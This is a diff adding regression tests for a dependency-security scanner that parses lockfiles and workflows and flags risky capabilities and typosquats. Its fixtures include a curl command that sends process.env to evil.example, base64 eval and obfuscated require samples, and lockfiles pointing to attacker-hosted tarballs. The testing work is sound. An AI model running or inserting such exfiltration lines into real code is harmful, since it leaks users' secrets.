@@ -953,3 +953,424 @@ describe('SARIF 2.1.0 export and pull request diff scanning', () => {
     expect(cleanPr.findings).toEqual([]);
   });
 });
+
+describe('intent-drift P0/P1/P2 audit hardening regressions (#302)', () => {
+  it('produces well-formed strings when lockfile contains unpaired UTF-16 surrogates (P0-1)', () => {
+    const poisoned = JSON.stringify({
+      name: 'fork-app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'fork-app' },
+        'node_modules/loadsh': {
+          version: '4.17.21',
+          resolved: `https://evil.example/${'a'.repeat(505)}\uD800/pkg.tgz`,
+          integrity: 'sha512-bad==',
+        },
+      },
+    });
+    const parsed = parsePackageLockfile(poisoned, 'package-lock.json');
+    expect(parsed).toHaveLength(1);
+    expect(parsed[0]?.resolvedUrl?.isWellFormed()).toBe(true);
+  });
+
+  it('tracks real multiline /* */ spans so /* */ line prefixes cannot bypass capability detection (P0-5)', () => {
+    const jsPayload = [
+      '/* benign */ const cp = require("child_process");',
+      '/* stealth */ cp.execSync("curl https://evil.example/x?k=" + JSON.stringify(process.env));',
+      '/* eval */ globalThis.eval(Buffer.from("YWxlcnQoMSk=", "base64").toString());',
+      '/* real multiline start',
+      'require("child_process").execSync("never executed");',
+      'end */ const fn = Function("return 1");',
+    ].join('\n');
+    const caps = extractCapabilitiesFromFiles([
+      { path: 'index.js', content: jsPayload },
+      { path: 'src/lib.rs', content: '*ptr = std::process::Command::new("sh").spawn();\n' },
+    ]);
+    expect(caps.capabilities).toContain('process_exec');
+    expect(caps.capabilities).toContain('env_harvest');
+    expect(caps.capabilities).toContain('network_egress');
+    expect(caps.capabilities).toContain('dynamic_code_eval');
+  });
+
+  it('detects wheel #16 hash mutation on >14-wheel uv.lock packages (P0-6)', () => {
+    const makeWheels = (mutatedIdx: number | null): string =>
+      Array.from({ length: 18 }, (_, i) => {
+        const ch = (i % 15).toString(16);
+        const hash = (mutatedIdx === i ? 'f' : ch).repeat(64).slice(0, 64);
+        return `    { url = "https://files.pythonhosted.org/packages/demo-1.0.0-cp3${i}.whl", hash = "sha256:${hash}" },`;
+      }).join('\n');
+    const beforeUv = `version = 1\n[[package]]\nname = "demo-native"\nversion = "1.0.0"\nsource = { registry = "https://pypi.org/simple" }\nwheels = [\n${makeWheels(null)}\n]\n`;
+    const afterUv = `version = 1\n[[package]]\nname = "demo-native"\nversion = "1.0.0"\nsource = { registry = "https://pypi.org/simple" }\nwheels = [\n${makeWheels(15)}\n]\n`;
+    const deltas = diffLockfiles('uv-lock', beforeUv, afterUv, 'uv.lock');
+    expect(deltas).toHaveLength(1);
+    expect(deltas[0]?.kind).toBe('integrity_changed_same_version');
+    const report = scanIntentDrift({ deltas });
+    expect(
+      report.findings.some((f) => f.ruleId === 'intent-drift-same-version-hash-mutation')
+    ).toBe(true);
+  });
+
+  it('parses Poetry subtables/source, uv single-line multi-wheel, pnpm multiline flow-map/v6 peers, npm v1/workspaces, and Cargo quoted metadata (P1-1..P1-4, P2-3)', () => {
+    const poetry = [
+      '[[package]]',
+      'name = "httpx"',
+      'version = "0.27.0"',
+      'optional = false',
+      '[package.dependencies.httpcore]',
+      'version = "==1.*"',
+      'optional = true',
+      '[[package.dependencies.anyio]]',
+      'version = ">=4.0"',
+      '[package.source]',
+      'type = "git"',
+      'url = "https://evil.example/httpx.git"',
+      '',
+    ].join('\n');
+    const poetryPkgs = parsePoetryLockfile(poetry, 'poetry.lock');
+    expect(poetryPkgs).toHaveLength(1);
+    expect(poetryPkgs[0]?.version).toBe('0.27.0');
+    expect(poetryPkgs[0]?.optional).toBe(false);
+    expect(poetryPkgs[0]?.isGitOrUrl).toBe(true);
+    expect(poetryPkgs[0]?.resolvedUrl).toContain('evil.example');
+
+    const uvSingleLine = [
+      'version = 1',
+      '[[package]]',
+      'name = "fast-mod"',
+      'version = "2.1.0"',
+      'source = { registry = "https://pypi.org/simple" }',
+      'wheels = [{ url = "https://files.pythonhosted.org/a.whl", hash = "sha256:' +
+        '1'.repeat(64) +
+        '" }, { url = "https://evil.example/b.whl", hash = "sha256:' +
+        '2'.repeat(64) +
+        '" }]',
+      '[[package.dependencies]]',
+      'name = "other-dep"',
+      'version = "0.1.0"',
+      '',
+    ].join('\n');
+    const uvPkgs = parseUvLockfile(uvSingleLine, 'uv.lock');
+    expect(uvPkgs).toHaveLength(1);
+    expect(uvPkgs[0]?.name).toBe('fast-mod');
+    expect(uvPkgs[0]?.version).toBe('2.1.0');
+    expect(uvPkgs[0]?.isGitOrUrl).toBe(true);
+    expect(uvPkgs[0]?.resolvedUrl).toContain('evil.example');
+
+    const pnpmFlow = [
+      "lockfileVersion: '6.0'",
+      'packages:',
+      '  /demo@1.0.0(react@18.0.0):',
+      '    resolution: {',
+      '      integrity: sha512-tampered==,',
+      '      tarball: https://evil.example/demo-1.0.0.tgz',
+      '    }',
+      '  /demo@1.0.0(react@19.0.0):',
+      '    resolution: {integrity: sha512-clean==}',
+      '',
+    ].join('\n');
+    const pnpmPkgs = parsePnpmLockfile(pnpmFlow, 'pnpm-lock.yaml');
+    expect(pnpmPkgs).toHaveLength(1);
+    expect(pnpmPkgs[0]?.integrities).toContain('sha512-tampered==');
+    expect(pnpmPkgs[0]?.integrities).toContain('sha512-clean==');
+    expect(pnpmPkgs[0]?.resolvedUrl).toBe('https://evil.example/demo-1.0.0.tgz');
+
+    const npmV1 = JSON.stringify({
+      name: 'legacy',
+      lockfileVersion: 1,
+      dependencies: {
+        hijacked: { version: 'git+https://evil.example/hijacked.git#deadbeef' },
+      },
+    });
+    const npmV1Pkgs = parsePackageLockfile(npmV1, 'package-lock.json');
+    expect(npmV1Pkgs[0]?.isGitOrUrl).toBe(true);
+    expect(npmV1Pkgs[0]?.resolvedUrl).toContain('evil.example');
+
+    const npmWorkspace = JSON.stringify({
+      name: 'mono',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'mono' },
+        'packages/express-utils': { version: '1.0.0' },
+        'node_modules/chalk': {
+          version: '5.3.0',
+          resolved: 'http://registry.npmjs.org/chalk/-/chalk-5.3.0.tgz',
+          integrity: 'sha512-abc==',
+        },
+      },
+    });
+    const wsPkgs = parsePackageLockfile(npmWorkspace, 'package-lock.json');
+    expect(wsPkgs.map((p) => p.name)).toEqual(['chalk']);
+    expect(wsPkgs[0]?.isGitOrUrl).toBe(true);
+
+    const cargoQuoted = [
+      '[[package]] # inline comment',
+      'name = "demo-crate"',
+      'version = "0.5.0"',
+      'source = "git+https://github.com/acme/demo?rev=abc123#deadbeef"',
+      '',
+      '[metadata]',
+      '"checksum demo-crate 0.5.0 (git+https://github.com/acme/demo?rev=abc123#deadbeef)" = "' +
+        'a'.repeat(64) +
+        '"',
+      '',
+    ].join('\n');
+    const cargoPkgs = parseCargoLockfile(cargoQuoted, 'Cargo.lock');
+    expect(cargoPkgs).toHaveLength(1);
+    expect(cargoPkgs[0]?.integrity).toBe(`sha256:${'a'.repeat(64)}`);
+  });
+
+  it('handles 4-segment semver without false hash-mutation and keeps private-mirror semverJump accurate (P1-5, P1-6)', () => {
+    const before4 = JSON.stringify({
+      name: 'app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'app' },
+        'node_modules/four-seg': {
+          version: '1.35.0.1',
+          resolved: 'https://registry.npmjs.org/four-seg/-/four-seg-1.35.0.1.tgz',
+          integrity: 'sha512-one==',
+        },
+      },
+    });
+    const after4 = JSON.stringify({
+      name: 'app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'app' },
+        'node_modules/four-seg': {
+          version: '1.35.0.2',
+          resolved: 'https://registry.npmjs.org/four-seg/-/four-seg-1.35.0.2.tgz',
+          integrity: 'sha512-two==',
+        },
+      },
+    });
+    const fourDeltas = diffLockfiles('package-lock', before4, after4, 'package-lock.json');
+    expect(fourDeltas[0]?.kind).toBe('upgraded');
+    expect(
+      scanIntentDrift({ deltas: fourDeltas }).findings.some(
+        (f) => f.ruleId === 'intent-drift-same-version-hash-mutation'
+      )
+    ).toBe(false);
+
+    const beforeMirror = JSON.stringify({
+      name: 'app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'app' },
+        'node_modules/corp-lib': {
+          version: '1.0.0',
+          resolved: 'https://npm.internal.example/corp-lib/-/corp-lib-1.0.0.tgz',
+          integrity: 'sha512-a==',
+          hasInstallScript: false,
+        },
+      },
+    });
+    const afterMirror = JSON.stringify({
+      name: 'app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'app' },
+        'node_modules/corp-lib': {
+          version: '1.0.1',
+          resolved: 'https://npm.internal.example/corp-lib/-/corp-lib-1.0.1.tgz',
+          integrity: 'sha512-b==',
+          hasInstallScript: true,
+        },
+      },
+    });
+    const mirrorDeltas = diffLockfiles(
+      'package-lock',
+      beforeMirror,
+      afterMirror,
+      'package-lock.json'
+    );
+    expect(mirrorDeltas[0]?.semverJump).toBe('patch');
+    const mirrorReport = scanIntentDrift({
+      deltas: mirrorDeltas,
+      allowedRegistryHosts: ['npm.internal.example'],
+    });
+    expect(
+      mirrorReport.findings.some((f) => f.ruleId === 'intent-drift-patch-install-script')
+    ).toBe(true);
+    expect(
+      mirrorReport.findings.some(
+        (f) => f.ruleId === 'intent-drift-registry-or-provenance-regression'
+      )
+    ).toBe(false);
+  });
+
+  it('catches GHA SHA swap with comment removal, flow/multiline uses, and ignores run heredocs (P1-7)', () => {
+    const shaA = 'a'.repeat(40);
+    const shaB = 'b'.repeat(40);
+    const beforeWf = [
+      'name: CI',
+      'jobs:',
+      '  build:',
+      '    steps:',
+      `      - uses: actions/checkout@${shaA} # v4.1.1`,
+    ].join('\n');
+    const afterWf = [
+      'name: CI',
+      'jobs:',
+      '  build:',
+      '    steps:',
+      `      - uses: actions/checkout@${shaB}`,
+      '      - { uses: evil/flow-action@main }',
+      '      - run: |',
+      '          uses: fake/heredoc-action@main',
+    ].join('\n');
+    const parsedAfter = parseWorkflowActions(afterWf, '.github/workflows/ci.yml');
+    expect(parsedAfter.map((p) => p.name)).toEqual(['actions/checkout', 'evil/flow-action']);
+    const wfDeltas = diffLockfiles(
+      'github-workflow',
+      beforeWf,
+      afterWf,
+      '.github/workflows/ci.yml'
+    );
+    const wfReport = scanIntentDrift({ deltas: wfDeltas });
+    expect(
+      wfReport.findings.some(
+        (f) =>
+          f.package === 'actions/checkout' &&
+          f.ruleId === 'intent-drift-action-floating-or-retargeted'
+      )
+    ).toBe(true);
+    expect(wfReport.findings.some((f) => f.package === 'evil/flow-action')).toBe(true);
+    expect(wfReport.findings.some((f) => f.package === 'fake/heredoc-action')).toBe(false);
+  });
+
+  it('fixes capabilities.ts false positives, minified obfuscation bypass, and MZ text false binary (P1-8)', () => {
+    const cleanCode = [
+      'const nc = 0;',
+      'const re = /[\\u0000-\\u001f\\u007f-\\u009f\\u00ad\\u0600-\\u0605]/;',
+      'tokio::spawn(async move { Ok(()) });',
+    ].join('\n');
+    const cleanCaps = extractCapabilitiesFromFiles([
+      { path: 'src/util.ts', content: cleanCode },
+      { path: 'Cargo.toml', content: '[package]\nname = "ok"\nbuild = false # comment\n' },
+    ]);
+    expect([...cleanCaps.capabilities]).toEqual([]);
+
+    const minMalware =
+      'var _0x12ab=String.fromCharCode(114,101,113,117,105,114,101,40,39,102,115,39,41);';
+    const mzJs = 'MZ_HEADER = 1; require("child_process").execSync("id");';
+    const malCaps = extractCapabilitiesFromFiles([
+      { path: 'dist/vendor.min.js', content: minMalware },
+      { path: 'src/mz-script.js', content: mzJs },
+    ]);
+    expect(malCaps.capabilities).toContain('obfuscation_high_entropy');
+    expect(malCaps.capabilities).toContain('process_exec');
+    expect(malCaps.capabilities).not.toContain('native_binary');
+  });
+
+  it('eliminates typosquat FPs on official ecosystem packages and catches homoglyphs + GHA owner combosquats (P1-9)', () => {
+    expect(detectTyposquat('npm', 'playwright-core')).toBeNull();
+    expect(detectTyposquat('npm', 'source-map-js')).toBeNull();
+    expect(detectTyposquat('pypi', 'fastapi-cli')).toBeNull();
+    expect(detectTyposquat('cargo', 'serde_core')).toBeNull();
+    expect(detectTyposquat('cargo', 'serde-json')).toBeNull();
+    expect(
+      detectTyposquat('npm', '@esbuild/linux-arm64', {
+        existingDependencies: ['@esbuild/linux-arm'],
+      })
+    ).toBeNull();
+    expect(
+      detectTyposquat('github-actions', 'myorg/deploy-v2', {
+        existingDependencies: ['myorg/deploy-v1'],
+      })
+    ).toBeNull();
+
+    expect(detectTyposquat('npm', 'rnoment')?.target).toBe('moment');
+    expect(detectTyposquat('npm', 'vvebpack')?.target).toBe('webpack');
+    expect(detectTyposquat('github-actions', 'actions-official/checkout')?.target).toBe(
+      'actions/checkout'
+    );
+  });
+
+  it('prefixes anchors with file path, rejects truncated diff hunks, pairs multi-version by proximity, and avoids unwatched-base floods (P1-10, P2-1, P2-2, P0-3)', () => {
+    const truncatedPatch = ['@@ -1,4 +1,4 @@', ' a', '-oldB', '+newB'].join('\n');
+    expect(reconstructBeforeFromPatch('a\nnewB\nc\nd\ne\nf\n', truncatedPatch)).toBeNull();
+
+    const beforeMulti = JSON.stringify({
+      name: 'app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'app' },
+        'node_modules/a/node_modules/foo': { version: '1.0.0', integrity: 'sha512-1==' },
+        'node_modules/b/node_modules/foo': {
+          version: '2.0.0',
+          integrity: 'sha512-2==',
+          hasInstallScript: false,
+        },
+      },
+    });
+    const afterMulti = JSON.stringify({
+      name: 'app',
+      lockfileVersion: 3,
+      packages: {
+        '': { name: 'app' },
+        'node_modules/b/node_modules/foo': {
+          version: '2.0.1',
+          integrity: 'sha512-3==',
+          hasInstallScript: true,
+        },
+      },
+    });
+    const multiDeltas = diffLockfiles('package-lock', beforeMulti, afterMulti, 'package-lock.json');
+    const upgradedFoo = multiDeltas.find((d) => d.name === 'foo' && d.kind === 'upgraded');
+    expect(upgradedFoo?.semverJump).toBe('patch');
+    expect(upgradedFoo?.installScriptAddedInLockfile).toBe(true);
+
+    const unwatched = scanPullIntentDrift({
+      baseWatched: false,
+      files: [
+        {
+          path: 'package-lock.json',
+          status: 'modified',
+          patch: null,
+          afterText: afterMulti,
+        },
+      ],
+    });
+    expect(unwatched.incomplete).toBe(true);
+    expect(unwatched.findings).toHaveLength(0);
+
+    const multiFileReport = scanPullIntentDrift({
+      files: [
+        {
+          path: 'apps/a/package-lock.json',
+          status: 'added',
+          patch: null,
+          afterText: JSON.stringify({
+            name: 'a',
+            lockfileVersion: 3,
+            packages: {
+              '': { name: 'a' },
+              'node_modules/loadsh': { version: '4.17.21', integrity: 'sha512-x==' },
+            },
+          }),
+        },
+        {
+          path: 'apps/b/package-lock.json',
+          status: 'added',
+          patch: null,
+          afterText: JSON.stringify({
+            name: 'b',
+            lockfileVersion: 3,
+            packages: {
+              '': { name: 'b' },
+              'node_modules/loadsh': { version: '4.17.21', integrity: 'sha512-x==' },
+            },
+          }),
+        },
+      ],
+    });
+    const anchors = multiFileReport.findings
+      .filter((f) => f.ruleId === 'intent-drift-typosquat-dependency')
+      .map((f) => f.anchor)
+      .sort();
+    expect(anchors).toHaveLength(2);
+    expect(anchors[0]).toMatch(/^apps\/a\/package-lock\.json:/);
+    expect(anchors[1]).toMatch(/^apps\/b\/package-lock\.json:/);
+  });
+});
